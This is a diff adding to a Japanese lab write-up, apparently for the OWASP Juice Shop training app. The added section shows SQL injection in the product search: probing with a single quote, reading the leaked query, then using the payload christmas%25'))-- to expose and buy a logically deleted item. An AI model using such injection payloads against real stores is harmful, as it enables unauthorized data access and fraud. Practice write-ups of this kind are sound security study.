@@ -190,3 +190,41 @@ coupons_2013.md.bak
 ```
 /ftp/coupons_2013.md.bak?md_debug=.md
 ```
+
+### 12.Weird Crypto
+
+
+### 13.Christmas Special
+ログインの際にSQLインジェクションが可能なことがわかっているので、  
+商品検索でのどうようなことができないか試してみる  
+
+ログインした状態で商品検索ボックスに
+```
+test'
+```
+等のキーワードを渡してみる（シングルクォート付きで）  
+デベロッパーツールのネットワークタブを開き、
+```
+search?q=test'
+```
+というリクエストが確認できるため、詳細を見てみると、  
+```
+Error: SQLITE_ERROR: near "'%'": syntax error
+SELECT * FROM Products WHERE ((name LIKE '%test'%' OR description LIKE '%test'%') AND deletedAt IS NULL) ORDER BY name
+```
+エラー情報とともに商品テーブルの情報も確認できる  
+```
+deletedAt IS NULL
+```
+に着目すると、物理削除ではなく論理削除をしているということが推測できる  
+```
+christmas%25'))--
+```
+上記で検索することにより、
+```
+SELECT * FROM Products WHERE ((name LIKE '%christmas%'))--
+```
+というSQLを組み立てることができる  
+%25 -> %(URLエンコード)  
+
+表示された商品を買い物かごに追加し、チェックアウトするｋとで達成
